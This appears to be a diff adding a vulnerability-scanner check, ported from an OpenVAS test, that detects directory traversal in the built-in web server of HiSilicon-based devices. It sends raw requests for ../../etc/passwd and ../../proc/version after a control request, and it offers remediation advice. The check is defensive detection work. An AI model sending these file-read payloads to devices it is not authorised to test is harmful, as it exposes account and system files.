@@ -1,0 +1,105 @@
+# HiSilicon ASIC firmware built-in web server — directory traversal file read (no CVE)
+#
+# The built-in web server of devices built on the HiSilicon chip set resolves a request line whose path has no
+# leading slash and starts with "../../", so "GET ../../etc/passwd HTTP/1.0" returns the file.
+#
+# Detection (QoD 70), raw request over the HTTP port:
+#   1. Control: "GET ../../etc/<random>" must not return a passwd entry or a kernel version line.
+#   2. "GET ../../etc/passwd" must return a "root:...:0:" entry, or "GET ../../proc/version" a "Linux version" line
+#      (the NVT's traversal files for Linux).
+# Only reads.
+#
+# Ported from OpenVAS/Greenbone NVT 2017/gb_hisilicon_mult_vulns_02_17.nasl (GPL-2.0-only)
+# (OID 1.3.6.1.4.1.25623.1.0.140171); improvement: absent-file control (the NVT would flag a server that answers
+# every path with the same text). Only the traversal of the NVT is tested, not the buffer overflow.
+uid: afb72c43-69b7-4568-a28d-cb0b36fb5e64
+name: "HiSilicon ASIC firmware web server directory traversal"
+description: |
+  The built-in web server of devices using the HiSilicon ASIC firmware serves files outside its web root when the
+  request line carries a path such as ../../etc/passwd without a leading slash.
+
+  This check sends that raw request for /etc/passwd and /proc/version, after a control request for a random file
+  name under ../../etc/ that must not return either content, and reports the device when a passwd entry or a
+  kernel version line comes back. The requests only read.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [hisilicon, asic, camera, dvr, path-traversal, http]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://seclists.org/fulldisclosure/2017/Feb/3"
+  # OpenVAS/Greenbone NASL 2017/gb_hisilicon_mult_vulns_02_17.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "nx" + rand_hex(5) }
+    store_as: g
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: init-pw
+    action: set_var
+    var_name: pw
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ver
+    action: set_var
+    var_name: ver
+    var_value: {connected: false, banner: ""}
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET ../../etc/{{g.ctl}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: ctl
+
+  - id: passwd
+    action: tcp_connect
+    port: "{{port}}"
+    condition: "ctl.connected == true"
+    send: "GET ../../etc/passwd HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: pw
+
+  - id: version
+    action: tcp_connect
+    port: "{{port}}"
+    condition: "ctl.connected == true"
+    send: "GET ../../proc/version HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: ver
+
+  - id: check
+    action: script
+    code: |
+      let s = |r| if type_of(r.banner) == "string" { r.banner } else { "" };
+      let is_pw = |b| ereg("root:.*:0:[01]:", b);
+      let is_ver = |b| ereg("Linux version [0-9]", b);
+      let cb = s.call(ctl);
+      let hit = is_pw.call(s.call(pw)) || is_ver.call(s.call(ver));
+      #{ ok: ctl.connected && cb != "" && !is_pw.call(cb) && !is_ver.call(cb) && hit }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "HiSilicon ASIC firmware web server directory traversal"
+        description: "A request line of the form GET ../../etc/passwd returned file content (a passwd entry or a kernel version line), while the same request for a random file name did not."
+        remediation: "Update the device firmware, or block access to its web server from untrusted networks."
+        confidence_delta: 0.40
+        qod: 70
+        evidence: "GET ../../etc/passwd (or ../../proc/version) on port {{port}} returned file content; a random file name did not"
+      stop: true
